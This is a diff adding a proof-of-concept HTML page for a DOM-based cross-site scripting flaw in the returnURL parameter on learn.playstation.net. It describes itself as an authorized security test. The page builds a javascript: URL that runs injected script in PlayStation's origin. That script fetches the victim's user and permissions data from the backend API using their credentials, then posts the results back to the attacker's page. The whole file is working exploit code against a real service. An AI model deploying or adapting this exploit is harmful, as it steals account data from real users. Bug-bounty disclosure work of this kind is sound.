@@ -1,0 +1,17 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>PoC: learn.playstation.net returnURL</title>
+<body style="font:16px sans-serif;margin:40px">
+<h2>Proof of concept: DOM XSS on learn.playstation.net (returnURL)</h2>
+<p>Authorized security test. The button opens PlayStation's page in a new window. After a click on "Continue Browsing" there, script in that origin calls the documentation API and sends the answer to this page.</p>
+<button id=b style="font-size:20px;padding:12px">Open PlayStation documentation</button>
+<pre id=o style="white-space:pre-wrap;border:1px solid #999;padding:12px;min-height:80px">waiting...</pre>
+<script>
+const code = `;
+const A='https://learn-be.playstation.net';
+const g=p=>fetch(A+p,{credentials:'include',headers:{Accept:'application/json','x-zoomin-product':'portal'}}).then(async r=>p+' -> '+r.status+' '+(await r.text()));
+Promise.all([g('/api/user'),g('/api/user/permissions')]).then(r=>{opener.postMessage({origin:document.domain,title:document.title,api:r},'*');alert(document.domain)});
+`.replace(/\n/g,' ');
+const u='https://learn.playstation.net/auth/page/localStorage/verify/q7zk@example.com?returnURL=javascript%3A%5Blocation%5D.map%28decodeURI%29.map%28setTimeout%29#%0A'+encodeURI(code);
+b.onclick=()=>window.open(u,'_blank');
+onmessage=e=>{o.textContent='message from '+e.origin+'\n'+JSON.stringify(e.data,null,1)};
+</script>
